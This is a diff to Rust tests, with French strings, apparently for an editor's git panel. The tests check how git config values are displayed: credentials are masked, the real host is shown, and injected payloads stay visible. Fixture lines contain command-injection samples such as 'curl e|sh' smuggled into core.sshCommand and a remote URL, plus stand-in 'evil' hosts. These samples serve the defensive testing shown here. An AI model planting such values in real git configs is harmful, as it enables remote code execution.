@@ -315,7 +315,7 @@ fn trust_lines_escape_and_stay_on_one_line() {
         [
             ("Crochet", "pre-commit\\u{a}\\u{200b}post"),
             ("core.fsmonitor", "ok\\u{a}\\u{202e}live = evil"),
-            ("http.proxy", "https://***@h (identifiants masqués)"),
+            ("http.proxy", "https://***@h/ (identifiants masqués)"),
         ]
     );
     assert_eq!(commands(1), "1 commande");
@@ -342,6 +342,29 @@ fn trust_lines_never_mask_payloads() {
             ("core.sshCommand", "ssh -o ProxyCommand=x://h?;curl e|sh"),
             ("remote.origin.url", "x://$(curl e|sh)@h"),
             ("url.https://u:pw@h/.insteadOf", "https://u:pw@h/?a"),
+        ]
+    );
+}
+
+/// Le masque est fait de l'URL analysée : l'hôte montré est celui où git ira, jamais un `@` du
+/// chemin.
+#[test]
+fn masked_url_keeps_the_real_host() {
+    let trust = v1::GitTrust {
+        keys: vec![
+            key("http.proxy", "http://u@evil/@good"),
+            key("remote.origin.url", "https://tok@evil.example/x@github.com"),
+        ],
+        ..Default::default()
+    };
+    assert_eq!(
+        pairs(&trust_lines(&trust)),
+        [
+            ("http.proxy", "http://***@evil/@good (identifiants masqués)"),
+            (
+                "remote.origin.url",
+                "https://***@evil.example/x@github.com (identifiants masqués)"
+            ),
         ]
     );
 }
@@ -640,4 +663,38 @@ fn double_secondary_enter_commits_once(cx: &mut TestAppContext) {
     cx.update(|cx| reread("lab", cx));
     until(cx, "relu", |_| fake.asked("GitStatusGet") > reads);
     assert_eq!(fake.asked("GitCommit"), 1);
+}
+
+/// L'issue d'une validation arrivée après « Résultat inconnu » ne vide pas le message tapé depuis ;
+/// celle de la validation en cours, texte inchangé, le vide.
+#[gpui::test]
+fn late_commit_done_keeps_new_message(cx: &mut TestAppContext) {
+    let fake = git_fake(cx);
+    set_status(&fake, vec![entry("a.rs", "M", ".")]);
+    let o = opened(cx, &fake);
+    let message = o.panel.read_with(cx, |p, _| p.message.clone());
+    let text = |cx: &mut TestAppContext| message.read_with(cx, |s, _| s.value().to_string());
+    let type_in = |cx: &mut TestAppContext, typed: &str| {
+        let mut vcx = painted(cx, &o);
+        vcx.update(|window, cx| message.update(cx, |s, cx| s.focus(window, cx)));
+        vcx.simulate_input(typed);
+    };
+    let commit = |cx: &mut TestAppContext, n: usize| {
+        let mut vcx = frame(cx, o.win.1);
+        click(&mut vcx, "scm-commit");
+        until(cx, "validation partie", |_| fake.asked("GitCommit") == n);
+        cx.run_until_parked();
+    };
+    type_in(cx, "Premier");
+    commit(cx, 1);
+    done(cx, &o.link, "op-1", None);
+    let _ = frame(cx, o.win.1);
+    assert_eq!(text(cx), "", "validation en cours, texte inchangé : vidé");
+    type_in(cx, "Second");
+    commit(cx, 2);
+    reconnect(cx, &o.link);
+    type_in(cx, " bis");
+    done(cx, &o.link, "op-2", None);
+    let _ = frame(cx, o.win.1);
+    assert_eq!(text(cx), "Second bis");
 }
